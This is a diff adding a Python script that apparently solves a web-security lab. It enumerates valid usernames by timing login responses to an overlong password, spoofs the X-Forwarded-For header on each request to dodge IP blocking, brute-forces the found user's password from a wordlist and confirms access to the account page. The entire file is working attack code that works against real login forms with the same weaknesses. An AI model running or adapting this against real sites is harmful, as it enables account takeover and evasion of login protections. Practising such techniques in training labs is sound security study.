@@ -1,0 +1,140 @@
+import functools
+import re
+import statistics
+import time
+
+import requests
+
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+login_url = f"{base_url}/login"
+
+USERNAMES_FILE = "usernames.txt"
+PASSWORDS_FILE = "passwords.txt"
+# technically i will need to give a conceptual review about this few lines
+# A long password makes the server hash it only for valid usernames, which adds measurable delay.
+LONG_PASSWORD = "a" * 100
+PAUSE = 0.5          # seconds between requests, so the lab is not flooded
+TOP_N = 5            # how many slowest usernames to re-measure
+ROUNDS = 3           # how many times to re-measure each of them
+
+
+def load_list(path):
+    with open(path, encoding="utf-8") as f:
+        return [line.strip() for line in f if line.strip()]
+
+
+def get_csrf(html):
+    match = re.search(r'name="csrf"[^>]*value="([^"]+)"', html) or \
+            re.search(r'value="([^"]+)"[^>]*name="csrf"', html)
+    return match.group(1) if match else None
+
+
+_ip_counter = 0
+
+
+def next_ip():
+    """Return a different spoofed client IP for each request, so the IP block does not trigger."""
+    global _ip_counter
+    _ip_counter += 1
+    return f"10.0.{_ip_counter // 250}.{_ip_counter % 250 + 1}"
+
+
+def retry(attempts=3, delay=3):
+    """Retry the wrapped function when a network error occurs."""
+    def decorator(func):
+        @functools.wraps(func)
+        def wrapper(*args, **kwargs):
+            for attempt in range(1, attempts + 1):
+                try:
+                    return func(*args, **kwargs)
+                except requests.RequestException as e:
+                    if attempt == attempts:
+                        raise
+                    print(f"[*] Attempt {attempt} failed ({type(e).__name__}), retrying in {delay}s...")
+                    time.sleep(delay)
+        return wrapper
+    return decorator
+
+
+@retry()
+def get_page(session, url):
+    return session.get(url, timeout=30, headers={"X-Forwarded-For": next_ip()})
+
+
+@retry()
+def timed_post(session, url, data):
+    """Send the login POST and time only this request. Retries are not included in the timing."""
+    start = time.perf_counter()
+    response = session.post(url, data=data, allow_redirects=False, timeout=60,
+                            headers={"X-Forwarded-For": next_ip()})
+    return time.perf_counter() - start, response
+
+
+def timed_login(username, password, session=None):
+    """Send one login attempt. Returns (elapsed seconds, response)."""
+    session = session or requests.Session()
+    page = get_page(session, login_url)
+    data = {'username': username, 'password': password}
+    token = get_csrf(page.text)
+    if token:
+        data['csrf'] = token
+    return timed_post(session, login_url, data)
+
+
+
+usernames = load_list(USERNAMES_FILE)
+print(f"[*] Timing {len(usernames)} usernames with a long password...")
+
+timings = {}
+for user in usernames:
+    elapsed, _ = timed_login(user, LONG_PASSWORD)
+    timings[user] = elapsed
+    time.sleep(PAUSE)
+
+median = statistics.median(timings.values())
+print(f"[*] Median response time: {median:.3f}s")
+
+candidates = sorted(timings, key=timings.get, reverse=True)[:TOP_N]
+print(f"[*] Re-measuring the {TOP_N} slowest usernames {ROUNDS} times each...")
+
+averages = {}
+for user in candidates:
+    samples = []
+    for _ in range(ROUNDS):
+        elapsed, _ = timed_login(user, LONG_PASSWORD)
+        samples.append(elapsed)
+        time.sleep(PAUSE)
+    averages[user] = statistics.mean(samples)
+    print(f"    {user}: first={timings[user]:.3f}s, samples={[round(s, 3) for s in samples]}, "
+          f"average={averages[user]:.3f}s")
+
+valid_user = max(averages, key=averages.get)
+print(f"[*] Most consistently slow username: {valid_user}")
+
+passwords = load_list(PASSWORDS_FILE)
+print(f"[*] Testing {len(passwords)} passwords for {valid_user}...")
+
+found_session = None
+found_password = None
+for pwd in passwords:
+    session = requests.Session()
+    _, r = timed_login(valid_user, pwd, session=session)
+    time.sleep(PAUSE)
+    if r.status_code == 302:
+        found_session = session
+        found_password = pwd
+        print(f"[*] Password found: {pwd}")
+        break
+
+if found_password is None:
+    print("[*] No password matched. Check the wordlist and the login response.")
+    exit(1)
+
+
+account = get_page(found_session, f"{base_url}/my-account")
+if valid_user in account.text:
+    print(f"[*] Account page for {valid_user} loaded.")
+else:
+    print(f"[*] Account page did not show {valid_user}. Status: {account.status_code}")
+
+print("[*] Check the lab banner to confirm it is solved.")
